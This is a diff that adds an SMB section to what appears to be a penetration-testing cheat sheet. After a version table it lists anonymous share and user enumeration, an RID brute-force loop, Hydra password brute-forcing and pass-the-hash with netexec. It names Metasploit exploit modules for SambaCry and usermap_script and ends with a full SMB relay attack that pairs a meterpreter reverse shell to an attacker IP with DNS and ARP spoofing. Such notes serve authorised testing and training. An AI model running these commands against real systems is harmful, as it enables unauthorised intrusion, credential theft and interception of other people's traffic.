@@ -484,3 +484,113 @@ nmap -sCV -p 139,445 <TARGET_IP>
 ```
 
 If the version is not clear from the scan, capture a null-session negotiation with `tcpdump` while running `smbclient -L <TARGET_IP>`, then inspect the SMB packet capture.
+
+
+## SMB / CIFS Versions
+
+| Version | Supported | Features |
+| :--- | :--- | :--- |
+| **CIFS** | Windows NT 4.0 | NetBIOS interface (TCP 137, 138, 139) |
+| **SMB 1.0** | Windows 2000 | Direct TCP (445) |
+| **SMB 2.0** | Vista / Server 2008 | Performance upgrades, improved message signing, caching |
+| **SMB 2.1** | Win 7 / Server 2008 R2 | Locking mechanisms |
+| **SMB 3.0** | Win 8 / Server 2012 | Multichannel, end-to-end encryption, remote storage |
+| **SMB 3.1.1** | Win 10 / Server 2016 | Integrity checking, AES-128 encryption |
+
+## Additional Enumeration & Access
+
+### `smbclient` & `smbget`
+
+```bash
+smbclient -N -L //<TARGET_IP>
+smbclient //<TARGET_IP>/<SHARE>
+smbget -R smb://<TARGET_IP>/anonymous
+```
+
+### `smbmap`
+
+```bash
+smbmap -H <TARGET_IP>
+smbmap -u "<USER>" -p "<PASS>" -H <TARGET_IP>
+smbmap -u "<USER>" -p "<NT>:<LM>" -H <TARGET_IP>
+smbmap -R -u "<USER>" -p "<PASS>" -H <TARGET_IP>
+smbmap -H <TARGET_IP> -r --depth 10 -A Groups.xml
+```
+
+### NetExec (`nxc`) / CrackMapExec
+
+```bash
+netexec smb <TARGET_IP> -u '' -p '' --shares
+netexec smb <TARGET_IP> -u 'guest' -p '' --shares
+netexec smb <TARGET_IP> -u '' -p '' --rid-brute
+netexec smb hosts.txt -u Administrator -H <NTLM_HASH> --local-auth
+```
+
+### Windows `net view` / `net use`
+
+```cmd
+net view <TARGET_IP>
+net use D: \\<TARGET_IP>\Documents
+net use K: \\<TARGET_IP>\K$
+dir D:
+```
+
+### `enum4linux` & `enum4linux-ng`
+
+```bash
+enum4linux -a <TARGET_IP>
+./enum4linux-ng.py <TARGET_IP> -A
+```
+
+### Nmap SMB Scripts
+
+```bash
+nmap -p 445 --script smb-protocols,smb-security-mode <TARGET_IP>
+nmap -p 445 --script smb-os-discovery,smb-enum-shares,smb-enum-users <TARGET_IP>
+nmap -p 445 --script smb-enum-sessions,smb-server-stats,smb-enum-domains,smb-enum-groups,smb-enum-services,smb-ls --script-args smbusername=<USER>,smbpassword=<PASS> <TARGET_IP>
+```
+
+### `rpcclient` & `samrdump.py`
+
+```bash
+rpcclient -U "" -N <TARGET_IP>
+# Inside rpcclient: srvinfo, enumdomains, querydominfo, netshareenumall, netsharegetinfo <share>, enumdomusers, queryuser <RID>, querygroup <RID>
+
+# RID brute-force loop
+for i in $(seq 500 1100); do rpcclient -N -U "" <TARGET_IP> -c "queryuser 0x$(printf '%x\n' $i)" | grep "User Name\|user_rid\|group_rid" && echo ""; done
+
+samrdump.py <TARGET_IP>
+```
+
+### Hydra & Metasploit
+
+```bash
+hydra -L common_users.txt -P unix_passwords.txt smb://<TARGET_IP>
+```
+
+- `auxiliary/scanner/smb/smb_version`
+- `auxiliary/scanner/smb/smb_login` (supports `PASS_FILE` with NTLM hashes & `CreateSession true`)
+- `exploit/linux/samba/is_known_pipename` (SambaCry CVE-2017-7494: Samba 3.5.0–4.4.14, 4.5.0–4.5.10, 4.6.0–4.6.4 with writable share)
+- `exploit/multi/samba/usermap_script` (Samba 3.0.20)
+- `exploit/windows/smb/psexec`
+
+### SMB Relay Attack (`smb_relay` + `dnsspoof` + `arpspoof`)
+
+```bash
+# 1. Metasploit SMB Relay
+use exploit/windows/smb/smb_relay
+set SRVHOST <ATTACKER_IP>
+set SMBHOST <TARGET_IP>
+set PAYLOAD windows/meterpreter/reverse_tcp
+set LHOST <ATTACKER_IP>
+exploit
+
+# 2. DNS Spoof
+echo "<ATTACKER_IP> *.sportsfoo.com" > dns
+dnsspoof -i eth1 -f dns
+
+# 3. ARP Spoof
+echo 1 > /proc/sys/net/ipv4/ip_forward
+arpspoof -i eth1 -t <VICTIM_IP> <GATEWAY_IP>
+arpspoof -i eth1 -t <GATEWAY_IP> <VICTIM_IP>
+```
